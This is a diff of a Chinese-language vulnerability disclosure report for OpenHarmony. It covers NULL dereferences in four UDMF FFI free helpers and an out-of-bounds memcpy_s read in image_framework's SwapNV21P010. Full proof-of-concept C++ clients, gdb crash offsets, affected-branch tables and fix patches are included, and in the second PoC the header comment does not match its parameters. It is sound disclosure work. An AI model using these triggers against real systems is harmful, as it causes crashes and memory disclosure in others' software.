-| 评级依据 | 4 个 FFI 导出释放函数未判空即解引用参数；传 NULL 分别在 unified_data_ffi.cpp:141、utils.cpp:49、unified_record_ffi.cpp:290 触发 SIGSEGV（真库 run_exit=139）；同库 FfiUDMFFreeStringData（free）与 FfiUDMFFreeArrI64Data（显式判空）均安全接受 NULL，属释放辅助族漏检 |
+| 组件 | foundation/distributeddatamgr/udmf |
+| 源码文件 | foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_data_ffi.cpp:139-152（FfiUDMFFreeDataProperties：L141 解引用 properties） |
+| 关键行号 | [139, 157] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-476 |
 
-```cpp
-// unified_data_ffi.cpp（本地修复前形态）
+> 源码片段（`foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_data_ffi.cpp:139-152（FfiUDMFFreeDataProperties：L141 解引用 properties）` 关键行号 [139, 157]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    prop->shareOptions = UDMF::ShareOptions(properties.shareOptions);
+    data->unifiedData_->SetProperties(prop);
+}
+
 FFI_EXPORT void FfiUDMFFreeDataProperties(CUnifiedDataProperties *properties)
 {
-    CParameters *p = properties->extras.head;   // L141 properties == NULL 时读地址 0
-    for (int64_t i = 0; i < properties->extras.size; i++) { ... }
+    CParameters *p = properties->extras.head;
+    for (int64_t i = 0; i < properties->extras.size; i++) {
+        free(p[i].key);
+        free(p[i].value);
+        p[i].key = nullptr;
+        p[i].value = nullptr;
+    }
     free(p);
     free(properties->tag);
+    p = nullptr;
     properties->tag = nullptr;
 }
+
 FFI_EXPORT void FfiUDMFFreeCArrString(CArrString *arrStr)
 {
-    Utils::FreeCArrString(*arrStr);             // L156 空引用 → utils.cpp:49 读 arrStr.head
-}
-// unified_record_ffi.cpp（本地修复前形态）
-FFI_EXPORT void FfiUDMFFreeCjValueType(CJValueType *val)
-{
-    if (val->string != nullptr) { ... }         // L290 val == NULL 时读地址 0
-}
-FFI_EXPORT void FfiUDMFFreeCRecord(CRecord *record)
-{
-    Utils::FreeCArrString(record->keys);        // L303 record == NULL 时读地址 0
-    Utils::FreeCArrString(record->values);
-}
+    Utils::FreeCArrString(*arrStr);
+
 ```
 
 ### 2. 漏洞详细描述
 
-`libcj_unified_data_channel_ffi.z.so` 导出 6 个 free 辅助函数：`FfiUDMFFreeStringData(char*)`（调 `free`，NULL 合法）与 `FfiUDMFFreeArrI64Data(CArrI64*)`（`if (ptr == nullptr || ptr->head == nullptr) return;`）能安全接受 NULL；而 `FfiUDMFFreeDataProperties`、`FfiUDMFFreeCArrString`、`FfiUDMFFreeCjValueType`、`FfiUDMFFreeCRecord` 四个入口首行即解引用传入指针（`properties->extras.head`、`*arrStr`、`val->string`、`record->keys`），传入 NULL 时在导出边界读地址 0 → SIGSEGV。释放辅助函数按 C 约定应容忍 NULL（类似 `free(NULL)`/`delete nullptr`），同一面板两个兄弟已判空而四个漏检，调用方在可选对象或异常路径传入空指针即崩溃。影响限调用进程，按 Medium 5.5 计。
+四个 FFI_EXPORT 释放辅助函数没有 NULL 检查：FfiUDMFFreeDataProperties 首行 `CParameters *p = properties->extras.head;`（unified_data_ffi.cpp:141）；FfiUDMFFreeCArrString 直接 `Utils::FreeCArrString(*arrStr)`（L156；utils.cpp:47-58 访问 arrStr.head）；FfiUDMFFreeCjValueType 首行 `if (val->string != nullptr)`（unified_record_ffi.cpp:290）；FfiUDMFFreeCRecord 首行 `Utils::FreeCArrString(record->keys)`（L303）。而同一面板的 FfiUDMFFreeStringData 调 free（free(NULL) 合法）与 FfiUDMFFreeArrI64Data `if (ptr == nullptr || ptr->head == nullptr) return;` 均安全接受 NULL，属释放函数族漏检。调用方在可选/空对象清理路径传入 NULL 即在 FFI 导出边界写/读地址 0 崩溃。
 
-**前置条件（如实说明）**：正常 CJ 运行时这些指针由 Cangjie 侧结构体地址传入；本条为 FFI 导出释放函数对参数指针缺少判空的 CWE-476（与既有 UDMF record/details 空指针族同库但入口不同），需直接调用导出符号传 NULL。影响限于调用进程，按 Medium 5.5 计。
+**触发条件**：分别调用 FfiUDMFFreeDataProperties(NULL)、FfiUDMFFreeCArrString(NULL)、FfiUDMFFreeCRecord(NULL)、FfiUDMFFreeCjValueType(NULL)（各模式独立进程）。对照：FfiUDMFFreeStringData(NULL) 与 FfiUDMFFreeArrI64Data(NULL) 正常返回，control_exit=0。
 
-**上游状态**：v6.0（dc6d44f9）与 v7.0（f6587826）四函数体均无判空（漏洞形态在位）；v4.1/v5.0 无 UDMF CJ 文件、v5.1 仅有构造器入口 → not_affected；master（770f3433）已为四个函数首行补 `if (x == nullptr) { return; }` → fixed。
+**影响路径**：FfiUDMFFreeDataProperties（unified_data_ffi.cpp:139-152）；同族 FfiUDMFFreeCArrString（L154-157）、FfiUDMFFreeCjValueType（unified_record_ffi.cpp:288-299）、FfiUDMFFreeCRecord（L301-309）
 
 ### 3. PoC 源代码
 
 ```c
-/* 真库 dlopen 驱动（cases/udmf_cj_free_null/poc.c） */
-FfiUDMFFreeDataProperties(NULL);   /* unified_data_ffi.cpp:141 SEGV */
-FfiUDMFFreeCArrString(NULL);       /* utils.cpp:49 SEGV */
-FfiUDMFFreeCRecord(NULL);          /* unified_record_ffi.cpp:302/303 SEGV */
-FfiUDMFFreeCjValueType(NULL);      /* unified_record_ffi.cpp:290 SEGV */
-/* control: */ FfiUDMFFreeStringData(NULL); FfiUDMFFreeArrI64Data(NULL); /* 正常返回 */
+/* Real-library client for UDMF CJ FFI free helpers dereferencing NULL.
+ *
+ * Target: real libcj_unified_data_channel_ffi.z.so
+ *   void FfiUDMFFreeDataProperties(CUnifiedDataProperties *properties);
+ *   void FfiUDMFFreeCArrString(CArrString *arrStr);
+ *   void FfiUDMFFreeCRecord(CRecord *record);
+ *   void FfiUDMFFreeCjValueType(CJValueType *val);
+ *
+ * Four exported free helpers dereference their pointer argument without a
+ * null check, while sibling helpers FfiUDMFFreeStringData (free(NULL)) and
+ * FfiUDMFFreeArrI64Data (explicit null check) safely accept NULL.
+ *
+ *   ./client <lib> control          -> free(NULL) siblings return normally
+ *   ./client <lib> trigger_props    -> FfiUDMFFreeDataProperties(NULL)
+ *   ./client <lib> trigger_arrstr   -> FfiUDMFFreeCArrString(NULL)
+ *   ./client <lib> trigger_record   -> FfiUDMFFreeCRecord(NULL)
+ *   ./client <lib> trigger_valtype  -> FfiUDMFFreeCjValueType(NULL)
+ */
+#include <dlfcn.h>
+#include <cstdint>
+#include <cstdio>
+#include <cstring>
+
+using FreePropsFn = void (*)(void *);
+using FreeArrStrFn = void (*)(void *);
+using FreeRecordFn = void (*)(void *);
+using FreeValTypeFn = void (*)(void *);
+using FreeStrFn = void (*)(char *);
+using FreeArrI64Fn = void (*)(void *);
+
+int main(int argc, char **argv)
+{
+    setvbuf(stdout, nullptr, _IONBF, 0);
+    setvbuf(stderr, nullptr, _IONBF, 0);
+    if (argc < 3) {
+        fprintf(stderr, "usage: %s <lib> <control|trigger_props|trigger_arrstr|trigger_record|trigger_valtype>\n", argv[0]);
+        return 2;
+    }
+    const char *mode = argv[2];
+    void *h = dlopen(argv[1], RTLD_NOW | RTLD_LOCAL);
+    if (h == nullptr) {
+        fprintf(stderr, "[run] dlopen failed: %s\n", dlerror());
+        return 2;
+    }
+    auto freeProps = reinterpret_cast<FreePropsFn>(dlsym(h, "FfiUDMFFreeDataProperties"));
+    auto freeArrStr = reinterpret_cast<FreeArrStrFn>(dlsym(h, "FfiUDMFFreeCArrString"));
+    auto freeRecord = reinterpret_cast<FreeRecordFn>(dlsym(h, "FfiUDMFFreeCRecord"));
+    auto freeValType = reinterpret_cast<FreeValTypeFn>(dlsym(h, "FfiUDMFFreeCjValueType"));
+    auto freeStr = reinterpret_cast<FreeStrFn>(dlsym(h, "FfiUDMFFreeStringData"));
+    auto freeArrI64 = reinterpret_cast<FreeArrI64Fn>(dlsym(h, "FfiUDMFFreeArrI64Data"));
+    if (freeProps == nullptr || freeArrStr == nullptr || freeRecord == nullptr || freeValType == nullptr ||
+        freeStr == nullptr || freeArrI64 == nullptr) {
+        fprintf(stderr, "[run] dlsym failed: %s\n", dlerror());
+        return 2;
+    }
+
+    if (strcmp(mode, "control") == 0) {
+        fprintf(stderr, "[run] control FfiUDMFFreeStringData(NULL)\n");
+        freeStr(nullptr);
+        fprintf(stderr, "[run] control FfiUDMFFreeArrI64Data(NULL)\n");
+        freeArrI64(nullptr);
+        fprintf(stderr, "[run] control siblings returned\n");
+        return 0;
+    }
+
+    if (strcmp(mode, "trigger_props") == 0) {
+        fprintf(stderr, "[run] trigger FfiUDMFFreeDataProperties(NULL)\n");
+        freeProps(nullptr);
+    } else if (strcmp(mode, "trigger_arrstr") == 0) {
+        fprintf(stderr, "[run] trigger FfiUDMFFreeCArrString(NULL)\n");
+        freeArrStr(nullptr);
+    } else if (strcmp(mode, "trigger_record") == 0) {
+        fprintf(stderr, "[run] trigger FfiUDMFFreeCRecord(NULL)\n");
+        freeRecord(nullptr);
+    } else if (strcmp(mode, "trigger_valtype") == 0) {
+        fprintf(stderr, "[run] trigger FfiUDMFFreeCjValueType(NULL)\n");
+        freeValType(nullptr);
+    } else {
+        fprintf(stderr, "[run] unknown mode %s\n", mode);
+        return 2;
+    }
+    fprintf(stderr, "[run] returned unexpectedly\n");
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/udmf_cj_free_null/poc.c`；脚本 `tools/harness/repro/udmf_cj_free_null/run.sh`。
-
-**运行结果（2026-12-17，真库 libcj_unified_data_channel_ffi.z.so）**：
-
-```
-control:   FfiUDMFFreeStringData(NULL) / FfiUDMFFreeArrI64Data(NULL) 返回，control_exit=0
-trigger_props:   SIGSEGV trigger_props_exit=139
-    gdb pc -> libcj_unified_data_channel_ffi.z.so file offset 0x173eb
-    llvm-addr2line：FfiUDMFFreeDataProperties.cfi unified_data_ffi.cpp:141
-trigger_arrstr:  SIGSEGV trigger_arrstr_exit=139
-    offset 0x17457 -> Utils::FreeCArrString utils.cpp:49（内联 FfiUDMFFreeCArrString unified_data_ffi.cpp:155）
-trigger_record:  SIGSEGV trigger_record_exit=139
-    offset 0x1f717 -> Utils::FreeCArrString utils.cpp:49（内联 FfiUDMFFreeCRecord unified_record_ffi.cpp:302/303）
-trigger_valtype: SIGSEGV trigger_valtype_exit=139
-    offset 0x1f6d4 -> FfiUDMFFreeCjValueType.cfi unified_record_ffi.cpp:290
-```
-
-**层级为「真库」**：直接驱动随树产出的 `out/x86_64_virt/distributeddatamgr/udmf/libcj_unified_data_channel_ffi.z.so`，客户端仅用树内 clang + musl sysroot 编译。证据：`tools/harness/repro/udmf_cj_free_null/evidence/{control,trigger_*}.log`、`gdb_*.log` 与 `symbolize.txt`。
+**PoC 使用方法**：
+['bash tools/harness/repro/udmf_cj_free_null/run.sh      # control exit 0; 四个 trigger 均 SIGSEGV exit 139', 'bash tools/harness/repro/udmf_cj_free_null/run_gdb.sh trigger_props  # gdb：libcj_unified_data_channel_ffi 0x173eb = unified_data_ffi.cpp:141']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/distributeddatamgr/udmf` 的 `libcj_unified_data_channel_ffi.z.so`（CJ UDMF FFI 释放辅助函数）。
-- **影响功能**：`FfiUDMFFreeDataProperties`、`FfiUDMFFreeCArrString`、`FfiUDMFFreeCjValueType`、`FfiUDMFFreeCRecord` 四个导出释放入口。
-- **影响版本**：v6.0（dc6d44f9）、v7.0（f6587826）affected；v4.1/v5.0/v5.1 not_affected；master（770f3433）fixed。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（5.5）。确定的空指针解引用（真库 SIGSEGV），影响限于调用进程。
+**影响的代码模块**：foundation/distributeddatamgr/udmf
+
+**影响的功能模块**：foundation/distributeddatamgr/udmf · interfaces/cj/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: ✅ fixed（分支实证：该分支基线已含修复）
+
+（本案例 6 分支：affected 2 = 符号探测 2；not_affected 3；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-四个释放函数首行增加 NULL 检查并返回（与上游 master 770f3433 修复及同库 `FfiUDMFFreeArrI64Data` 一致；补丁 `cases/udmf_cj_free_null/patch.diff`，镜像 `patches/udmf_cj_free_null.patch`）：
+在四个释放函数首行增加 NULL 检查并直接返回（与 FfiUDMFFreeArrI64Data 及上游 master 770f3433 修复一致）：`if (properties/arrStr/val/record == nullptr) { return; }`。补丁见 cases/udmf_cj_free_null/patch.diff（镜像 patches/udmf_cj_free_null.patch，覆盖 2 文件 4 函数）。
 
-```cpp
-if (properties == nullptr) { return; }   /* 及 arrStr / val / record 同理 */
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_data_ffi.cpp
++++ b/foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_data_ffi.cpp
+@@ -138,6 +138,9 @@
+ 
+ FFI_EXPORT void FfiUDMFFreeDataProperties(CUnifiedDataProperties *properties)
+ {
++    if (properties == nullptr) {
++        return;
++    }
+     CParameters *p = properties->extras.head;
+     for (int64_t i = 0; i < properties->extras.size; i++) {
+         free(p[i].key);
+@@ -153,6 +156,9 @@
+ 
+ FFI_EXPORT void FfiUDMFFreeCArrString(CArrString *arrStr)
+ {
++    if (arrStr == nullptr) {
++        return;
++    }
+     Utils::FreeCArrString(*arrStr);
+ }
+ }
+--- a/foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_record_ffi.cpp
++++ b/foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_record_ffi.cpp
+@@ -287,6 +287,9 @@
+ 
+ FFI_EXPORT void FfiUDMFFreeCjValueType(CJValueType *val)
+ {
++    if (val == nullptr) {
++        return;
++    }
+     if (val->string != nullptr) {
+         free(val->string);
+         val->string = nullptr;
+@@ -300,6 +303,9 @@
+ 
+ FFI_EXPORT void FfiUDMFFreeCRecord(CRecord *record)
+ {
++    if (record == nullptr) {
++        return;
++    }
+     Utils::FreeCArrString(record->keys);
+     Utils::FreeCArrString(record->values);
+     record->keys.head = nullptr;
+
 ```
 
 ---
@@ -7567,16 +13623,19 @@ if (properties == nullptr) { return; }   /* 及 arrStr / val / record 同理 */
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/multimedia/image_framework（libimage_native.z.so） |
-| 源码文件 | frameworks/innerkitsimpl/converter/src/image_format_convert_utils.cpp |
-| 关键行号 | `SwapNV21P010(DestConvertInfo&)` L372-393（L374-375 `midBufferSize = (destInfo.yStride * destInfo.height + destInfo.uvStride * ((height + 1) / 2)) * 2`；L387 `memcpy_s(midBuffer, midBufferSize, destInfo.buffer, midBufferSize)` 无 bufferSize 校验）；调用链 `RGBA1010102ToNV21P010`（L1130+）→ `RGBToYuvP010` → `RGBA1010102ToP010SoftDecode`（L514-585）→ `SwapNV21P010` |
-| CVE 编号 | （新发现；master ec5bd934 已修复） |
-| CWE 分类 | CWE-125（越界读） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:L/I:N/A:H` = 6.1） |
-| 评级依据 | SwapNV21P010 按调用方 DestConvertInfo 计算 midBufferSize 后未与 bufferSize 校验即作为 memcpy_s 读取长度；dest 64×64、bufferSize=192 时 midBufferSize=12288，memcpy_s 读越界至保护页 SIGSEGV（真库 run_exit=139，image_format_convert_utils.cpp:387）；越界数据随后可能写回输出缓存在 |
+| 组件 | foundation/multimedia/image_framework |
+| 源码文件 | foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert_utils.cpp:372-393（SwapNV21P010：L374-375 midBufferSize，L387 memcpy_s 无 bufferSize 校验） |
+| 关键行号 | [372, 393] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-125 |
 
-```cpp
-// image_format_convert_utils.cpp（本地修复前形态）
+> 源码片段（`foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert_utils.cpp:372-393（SwapNV21P010：L374-375 midBufferSize，L387 memcpy_s 无 bufferSize 校验）` 关键行号 [372, 393]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    }
+    return true;
+}
+
 static bool SwapNV21P010(DestConvertInfo &destInfo)
 {
     size_t midBufferSize = (destInfo.yStride * destInfo.height +
@@ -7585,68 +13644,224 @@ static bool SwapNV21P010(DestConvertInfo &destInfo)
         IMAGE_LOGE("Invalid destination buffer size calculation!");
         return false;
     }
-    uint8_t *midBuffer = new (std::nothrow) uint8_t[midBufferSize]();
-    if (memcpy_s(midBuffer, midBufferSize, destInfo.buffer, midBufferSize) != 0) { // L387 未核对 bufferSize
-        ...
+    uint8_t *midBuffer = nullptr;
+    midBuffer = new(std::nothrow) uint8_t[midBufferSize]();
+    if (midBuffer == nullptr) {
+        IMAGE_LOGE("apply space for dest buffer failed!");
+        return false;
+    }
+
+    if (memcpy_s(midBuffer, midBufferSize, destInfo.buffer, midBufferSize) != 0) {
+        IMAGE_LOGE("Failed to copy memory for YCRCB!");
+        delete[] midBuffer;
+        return false;
+    }
+    SrcConvertParam midParam = {destInfo.width, destInfo.height};
+    DestConvertParam destParam = {destInfo.width, destInfo.height};
+
+    midParam.slice[0] = midBuffer + destInfo.yOffset;
+    midParam.slice[1] = midBuffer + destInfo.uvOffset * TWO_SLICES;
+    midParam.stride[0] = static_cast<int>(destInfo.yStride) * TWO_SLICES;
+
 ```
 
 ### 2. 漏洞详细描述
 
-`ImageFormatConvertUtils::RGBA1010102ToNV21P010(srcBuffer, rgbInfo, destInfo, colorSpace)` 先经 `RGBToYuvP010` → `RGBA1010102ToP010SoftDecode` 按 `RGBDataInfo` 的几何转换（8×8 时写 192 字节），随后因 `destInfo.format == PixelFormat::YCRCB_P010` 调用 `SwapNV21P010(destInfo)`。`SwapNV21P010` 用 `destInfo.yStride * destInfo.height + destInfo.uvStride * ceil(height/2)` 计算 `midBufferSize`，只检查 `==0`/`> PIXEL_MAP_MAX_RAM_SIZE`，**没有核对 `destInfo.bufferSize`**，随即 `memcpy_s(midBuffer, midBufferSize, destInfo.buffer, midBufferSize)` 从 `destInfo.buffer` 读取 `midBufferSize` 字节。调用方给出 `RGBDataInfo{8,8}` 但 `DestConvertInfo{width=64,height=64,yStride=uvStride=64,bufferSize=192}` 时 `midBufferSize=12288`，`memcpy_s` 从 192 字节规格的目标缓冲越界读取，读到未映射页即 SIGSEGV；读到的越界内容在后续 swap 中会被写回输出缓冲，存在信息泄露面。v5.0/v5.1/v6.0 的 `SwapNV21P010` 以 `(width*height + 2*ceil(w/2)*ceil(h/2))*2` 计算 midBufferSize（同样不校验 `destInfo.bufferSize`），同一组 dest 64×64 参数下亦为 12288 → 同样越界读；v7.0 改为按 yStride/uvStride 计算，同样无校验。
+SwapNV21P010(DestConvertInfo&)（L372）以 destInfo.yStride/destInfo.height/uvStride/height 计算 midBufferSize（L374-375：`(destInfo.yStride * destInfo.height + destInfo.uvStride * ((destInfo.height + 1) / TWO_SLICES)) * TWO_SLICES`），只判 ==0 或 > PIXEL_MAP_MAX_RAM_SIZE；L387 `memcpy_s(midBuffer, midBufferSize, destInfo.buffer, midBufferSize)` 按该值从 destInfo.buffer 读取，未核对 destInfo.bufferSize（也未检查 buffer 非空）。导出入口 RGBA1010102ToNV21P010 先用 RGBDataInfo 8×8 完成 RGBA1010102ToP010SoftDecode（仅写 192 字节），随后因 destInfo.format==YCRCB_P010 进入 SwapNV21P010；当调用方 destInfo.width/height=64×64、yStride=uvStride=64、bufferSize=192 时 midBufferSize=12288，memcpy_s 读取 12288 字节越过目标缓冲/映射边界。v5.0/v5.1/v6.0 的 SwapNV21P010 改用 width/height 计算 midBufferSize=(w*h + 2*ceil(w/2)*ceil(h/2))*2，同样不校验 bufferSize，相同 dest 64×64 参数下同样越界读。master ec5bd934 在 SwapNV21P010 中新增 buffer==nullptr 与 (allocType != DMA_ALLOC && bufferSize < midBufferSize) 检查并将乘法提升到 size_t。
 
-**前置条件（如实说明）**：需要直接调用导出 API 并构造 `DestConvertInfo` 的 width/height/stride 与其 `bufferSize` 不一致（正常 PixelMap 转换路径由 `CreateMemory` 生成与宽高一致的 bufferSize 与 stride，不触发）；本条与 #54（uint32 预算回绕）、#55（dest 尺寸不一致写）同属转换库对调用方元数据缺少一致性校验，但触发点为 P010 输出交换阶段的越界读。影响为越界读/崩溃及潜在输出侧信息泄露，按 Medium 6.1 计。
+**触发条件**：调用 ImageFormatConvertUtils::RGBA1010102ToNV21P010(src=8×8 RGBA_1010102 256B, RGBDataInfo{8,8,32}, DestConvertInfo{width=64,height=64,format=YCRCB_P010,allocType=0,buffer=页首可读写页,bufferSize=192,yStride=64,uvStride=64}, SRGB)。对照：destInfo 8×8、yStride=uvStride=8、bufferSize=192 时 midBufferSize=192，返回 true、control_exit=0。
 
-**上游状态**：v4.1 无 converter 文件；v5.0（b7622e00）、v5.1（3d19879d）、v6.0（bb307c2d）、v7.0（a495bcfa）affected；master（ec5bd934）在 SwapNV21P010 增加 `destInfo.buffer == nullptr || (destInfo.allocType != AllocatorType::DMA_ALLOC && destInfo.bufferSize < midBufferSize)` 检查并将乘法提升到 size_t → fixed。
+**影响路径**：ImageFormatConvertUtils::RGBA1010102ToNV21P010（→ RGBToYuvP010 → RGBA1010102ToP010SoftDecode → SwapNV21P010 L372-393，L387 memcpy_s）
 
 ### 3. PoC 源代码
 
 ```c
-/* 真库 dlopen 驱动（cases/image_p010_swap_bufsize_oob/poc.c） */
-RGBDataInfo rgb = { 8, 8, 32 };
-DestConvertInfo dest = { .width=64, .height=64, .format=YCRCB_P010, .allocType=0,
-    .buffer=mmap页首, .bufferSize=192, .yStride=64, .uvStride=64 };
-RGBA1010102ToNV21P010(src8x8, rgb, dest, SRGB);  /* SwapNV21P010 midBufferSize=12288; memcpy_s OOB read */
+/* Real-library client for ImageFormatConvertUtils::RGBA1010102ToNV21P010
+ * SwapNV21P010 destination buffer-size mismatch (out-of-bounds read).
+ *
+ * Target: real libimage_native.z.so
+ *   OHOS::Media::ImageFormatConvertUtils::RGBA1010102ToNV21P010(
+ *       const uint8_t* srcBuffer, const RGBDataInfo& rgbInfo,
+ *       DestConvertInfo& destInfo, ColorSpace)
+ *   symbol _ZN4OHOS5Media23ImageFormatConvertUtils21RGBA1010102ToNV21P010EPKhRKNS0_11RGBDataInfoERNS0_15DestConvertInfoENS0_10ColorSpaceE
+ *
+ * RGB10ToYuvP010 -> RGBA1010102ToP010SoftDecode -> SwapNV21P010 computes
+ *   midBufferSize = (destInfo.yStride * destInfo.height +
+ *                    destInfo.uvStride * ((destInfo.height + 1) / 2)) * 2;
+ * without checking it against destInfo.bufferSize, then copies midBufferSize
+ * bytes from destInfo.buffer.  The caller supplies yStride=512 with an 8x8
+ * frame (bufferSize=192): midBufferSize becomes 8256, and memcpy_s reads past
+ * the destination buffer into the following guard page.
+ *
+ *   ./client <lib> control -> 8x8, yStride=8, bufferSize=192 (equal), exit 0
+ *   ./client <lib> trigger -> 8x8, yStride=512, bufferSize=192, SIGSEGV
+ */
+#define _GNU_SOURCE
+#include <dlfcn.h>
+#include <sys/mman.h>
+#include <unistd.h>
+#include <cstdint>
+#include <cstdio>
+#include <cstring>
+#include <cstdlib>
+#include <vector>
+
+struct RGBDataInfo {
+    int32_t width;
+    int32_t height;
+    uint32_t stride;
+};
+
+struct YUVConvertColorSpaceDetails {
+    uint8_t srcRange;
+    uint8_t dstRange;
+    int32_t srcYuvConversion;
+    int32_t dstYuvConversion;
+};
+
+struct DestConvertInfo {
+    uint32_t width;
+    uint32_t height;
+    int32_t format;
+    int32_t allocType;
+    uint8_t *buffer;
+    uint32_t bufferSize;
+    uint32_t yStride;
+    uint32_t uvStride;
+    uint32_t yOffset;
+    uint32_t uvOffset;
+    void *context;
+    YUVConvertColorSpaceDetails yuvConvertCSDetails;
+};
+
+using ConvertFn = bool (*)(const uint8_t *, const RGBDataInfo &, DestConvertInfo &, int32_t);
+
+static const char *kSym =
+    "_ZN4OHOS5Media23ImageFormatConvertUtils21RGBA1010102ToNV21P010EPKhRKNS0_11RGBDataInfoERNS0_15DestConvertInfoENS0_10ColorSpaceE";
+
+int main(int argc, char **argv)
+{
+    setvbuf(stdout, nullptr, _IONBF, 0);
+    setvbuf(stderr, nullptr, _IONBF, 0);
+    if (argc < 3) {
+        fprintf(stderr, "usage: %s <lib> <control|trigger>\n", argv[0]);
+        return 2;
+    }
+    const bool control = (strcmp(argv[2], "control") == 0);
+    void *h = dlopen(argv[1], RTLD_NOW | RTLD_LOCAL);
+    if (h == nullptr) {
+        fprintf(stderr, "[run] dlopen failed: %s\n", dlerror());
+        return 2;
+    }
+    auto fn = reinterpret_cast<ConvertFn>(dlsym(h, kSym));
+    if (fn == nullptr) {
+        fprintf(stderr, "[run] dlsym failed: %s\n", dlerror());
+        return 2;
+    }
+
+    const uint32_t w = 8, hgt = 8;
+    std::vector<uint8_t> src(w * hgt * 4, 0x40);
+    RGBDataInfo rgb = { static_cast<int32_t>(w), static_cast<int32_t>(hgt), w * 4 };
+
+    const size_t pageSize = static_cast<size_t>(sysconf(_SC_PAGESIZE));
+    uint8_t *region = static_cast<uint8_t *>(mmap(nullptr, 2 * pageSize,
+        PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0));
+    if (region == MAP_FAILED) {
+        perror("mmap");
+        return 2;
+    }
+    if (mprotect(region + pageSize, pageSize, PROT_NONE) != 0) {
+        perror("mprotect");
+        return 2;
+    }
+    memset(region, 0, 192);
+
+    DestConvertInfo dest = {};
+    dest.width = control ? w : 64u;
+    dest.height = control ? hgt : 64u;
+    dest.format = 12; /* PixelFormat::YCRCB_P010 */
+    dest.allocType = 0;
+    dest.buffer = region;
+    dest.bufferSize = 192;
+    dest.yStride = control ? 8u : 64u;
+    dest.uvStride = control ? 8u : 64u;
+    dest.yOffset = 0;
+    dest.uvOffset = 0;
+
+    uint64_t midSize = (static_cast<uint64_t>(dest.yStride) * dest.height +
+        static_cast<uint64_t>(dest.uvStride) * ((dest.height + 1) / 2)) * 2;
+    fprintf(stderr, "[run] %s RGBA1010102ToNV21P010 rgb=%ux%u dest=%ux%u bufferSize=%u yStride=%u "
+        "uvStride=%u -> SwapNV21P010 midBufferSize=%llu (buffer at %p, page end %p)\n",
+        control ? "control" : "trigger", w, hgt, dest.width, dest.height, dest.bufferSize, dest.yStride,
+        dest.uvStride, static_cast<unsigned long long>(midSize),
+        static_cast<void *>(dest.buffer), static_cast<void *>(region + pageSize));
+    fflush(stderr);
+    bool ok = fn(src.data(), rgb, dest, 2 /* ColorSpace::SRGB */);
+    fprintf(stderr, "[run] returned %s\n", ok ? "true" : "false");
+    fflush(stderr);
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/image_p010_swap_bufsize_oob/poc.c`；脚本 `tools/harness/repro/image_p010_swap_bufsize_oob/run.sh`。
-
-**运行结果（2026-12-17，真库 libimage_native.z.so）**：
-
-```
-trigger: [run] trigger RGBA1010102ToNV21P010 rgb=8x8 dest=64x64 bufferSize=192 yStride=64 uvStride=64
-                 -> SwapNV21P010 midBufferSize=12288
-         (SIGSEGV) trigger_exit=139
-         gdb: memcpy <- libsec_shared memcpy_s (0x4365) <- libimage_native offset 0xbd049
-         反汇编：bd037 movq 16(%r15),%rdx（src=destInfo.buffer）；bd044 callq memcpy_s@plt
-         llvm-addr2line：OHOS::Media::SwapNV21P010 image_format_convert_utils.cpp:387
-control: [run] control RGBA1010102ToNV21P010 rgb=8x8 dest=8x8 bufferSize=192 yStride=8 uvStride=8
-                 -> SwapNV21P010 midBufferSize=192
-         [run] returned true，control_exit=0
-```
-
-**层级为「真库」**：直接驱动随树产出的 `out/x86_64_virt/multimedia/image_framework/libimage_native.z.so`，客户端仅用树内 clang + musl sysroot 编译。证据：`tools/harness/repro/image_p010_swap_bufsize_oob/evidence/{control,trigger,gdb_trigger}.log` 与 `symbolize.txt`。
+**PoC 使用方法**：
+['bash tools/harness/repro/image_p010_swap_bufsize_oob/run.sh      # 真库 trigger SIGSEGV exit 139; control exit 0', 'bash tools/harness/repro/image_p010_swap_bufsize_oob/run_gdb.sh  # gdb：libimage_native 0xbd049 = SwapNV21P010 image_format_convert_utils.cpp:387']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/multimedia/image_framework` 的 `libimage_native.z.so`（ImageFormatConvertUtils P010 输出转换）。
-- **影响功能**：`RGBA1010102ToNV21P010` / `RGBA1010102ToNV12P010` 等经 `RGBA1010102ToP010SoftDecode` → `SwapNV21P010` 的 P010 输出交换路径（`destInfo.format == YCRCB_P010`）。
-- **影响版本**：v5.0（b7622e00）、v5.1（3d19879d）、v6.0（bb307c2d）、v7.0（a495bcfa）affected；v4.1 无 converter → not_affected；master（ec5bd934）fixed。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（6.1）。未校验目标缓冲尺寸导致 memcpy_s 越界读（真库 SIGSEGV），且越界内容可能进入输出。
